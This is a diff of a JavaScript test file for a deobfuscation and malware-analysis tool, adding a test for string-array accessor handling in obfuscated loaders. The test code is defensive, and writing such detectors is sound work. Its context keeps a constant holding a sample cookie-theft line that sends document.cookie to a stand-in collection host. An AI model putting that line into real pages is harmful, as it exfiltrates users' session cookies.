@@ -5,7 +5,7 @@ import { readFileSync, readdirSync } from 'node:fs';
 import { spawnSync } from 'node:child_process';
 import { fileURLToPath } from 'node:url';
 import { parse } from 'acorn';
-import { analyze, extractIndicators } from '../src/index.js';
+import { analyzeSync as analyze, extractIndicators } from '../src/index.js';
 import { emulate, analyzeWithEmulation } from '../src/emulate.js';
 import { mangledLoader, selfDefiningLoader, wrappedLoader } from './helpers/obfuscated.js';
 
@@ -31,6 +31,14 @@ function growth(make, size) {
 const LINEAR = 9; // between the 4 of linear work and the 16 of quadratic work
 const HANG = 60_000; // not a speed limit: only tells a finished run from one that would never end
 const STEAL = "fetch('https://collect.example.net/c?' + document.cookie)";
+
+test('keeps string-array plumbing when a resolved value is too large to inline', () => {
+  const source = selfDefiningLoader('https://example.net/' + 'a'.repeat(5000));
+  const accessor = /function\s+(_0x[\da-f]+)\(/.exec(source)[1];
+  const output = analyze(source).deobfuscated.code;
+  assert.ok(output.includes(`function ${accessor}(`));
+  assert.ok(parses(output));
+});
 
 // --- hostile HTML must not read as nothing ---------------------------------------------------
 
